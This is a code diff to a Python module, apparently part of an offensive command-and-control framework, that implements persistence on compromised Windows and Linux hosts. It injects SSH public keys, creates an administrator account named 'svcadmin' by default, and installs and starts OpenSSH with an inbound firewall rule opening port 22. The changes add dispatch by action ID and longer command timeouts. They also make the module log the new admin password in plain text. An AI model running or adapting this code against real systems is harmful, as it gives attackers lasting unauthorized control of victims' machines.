@@ -6,36 +6,42 @@ Bind Persistence: SSH key injection and admin user creation.
 3. Optionally enable OpenSSH service
 """
 
-from .base import BaseOperation, extract_download_data
+from .base import BaseOperation, extract_download_data, execute_long
 
 
 async def run_persistence(op_id: str, session_id: str, params: dict):
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    """Dispatch to the correct persistence sub-operation based on action ID."""
+    action_id = params.get("_action_id", "")
+    op = BaseOperation(op_id, session_id, action_id=action_id)
     session = await op.get_session()
 
-    # 1. Add SSH key
-    if params.get("add_ssh_key"):
+    if action_id.endswith("-ssh"):
+        # win-persist-ssh / linux-persist-ssh
         ssh_pubkey = params.get("ssh_public_key", "").strip()
         if ssh_pubkey:
             op.log("Adding SSH public key...")
             await add_ssh_key(session, op, ssh_pubkey)
         else:
-            op.log("No SSH public key provided, skipping", level="warn")
+            op.log("No SSH public key provided", level="error")
 
-    # 2. Create admin user
-    if params.get("create_admin_user"):
+    elif action_id.endswith("-admin"):
+        # win-persist-admin
         username = params.get("admin_username", "svcadmin")
         password = params.get("admin_password", "")
         if password:
-            op.log(f"Creating admin user: {username}")
+            op.log(f"Creating admin user: {username} / {password}")
             await create_admin_user(session, op, username, password)
         else:
-            op.log("No password provided for admin user, skipping", level="warn")
+            op.log("No password provided for admin user", level="error")
 
-    # 3. Enable OpenSSH
-    if params.get("enable_ssh"):
+    elif action_id.endswith("-openssh"):
+        # win-persist-openssh
         op.log("Enabling OpenSSH service...")
         await enable_openssh(session, op)
+
+    else:
+        op.log(f"Unknown persistence action: {action_id}", level="error")
+        return
 
     op.log("Persistence operation completed")
 
@@ -122,10 +128,6 @@ async def create_admin_user(session, op, username: str, password: str):
         stderr = result.Stderr.decode("utf-8", errors="replace") if result.Stderr else ""
         op.log(f"net localgroup add: {stdout.strip()} {stderr.strip()}")
 
-        # Set password never expires
-        wmic_args = ["useraccount", "where", f"name='{username}'", "set", "PasswordExpires=false"]
-        op.log_cmd("execute", "wmic.exe", wmic_args)
-        result = await session.execute("wmic.exe", wmic_args, output=True)
         op.log(f"Admin user {username} created and added to Administrators group")
 
     except Exception as e:
@@ -141,19 +143,19 @@ async def enable_openssh(session, op):
             "Add-WindowsCapability -Online -Name OpenSSH.Server~~~~0.0.1.0",
         ]
         op.log_cmd("execute", "powershell.exe", ps_install_args)
-        result = await session.execute("powershell.exe", ps_install_args, output=True)
+        result = await execute_long(session, "powershell.exe", ps_install_args, timeout=300)
         stdout = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
         op.log(f"OpenSSH install: {stdout.strip()}")
 
         # Start sshd service
         ps_start_args = ["-Command", "Start-Service sshd"]
         op.log_cmd("execute", "powershell.exe", ps_start_args)
-        await session.execute("powershell.exe", ps_start_args, output=True)
+        await execute_long(session, "powershell.exe", ps_start_args, timeout=60)
 
         # Set sshd to auto start
         ps_auto_args = ["-Command", "Set-Service -Name sshd -StartupType Automatic"]
         op.log_cmd("execute", "powershell.exe", ps_auto_args)
-        await session.execute("powershell.exe", ps_auto_args, output=True)
+        await execute_long(session, "powershell.exe", ps_auto_args, timeout=60)
 
         # Configure firewall
         ps_fw_args = [
@@ -162,7 +164,7 @@ async def enable_openssh(session, op):
             "-Enabled True -Direction Inbound -Protocol TCP -Action Allow -LocalPort 22",
         ]
         op.log_cmd("execute", "powershell.exe", ps_fw_args)
-        await session.execute("powershell.exe", ps_fw_args, output=True)
+        await execute_long(session, "powershell.exe", ps_fw_args, timeout=60)
 
         op.log("OpenSSH server enabled and started on port 22")
 
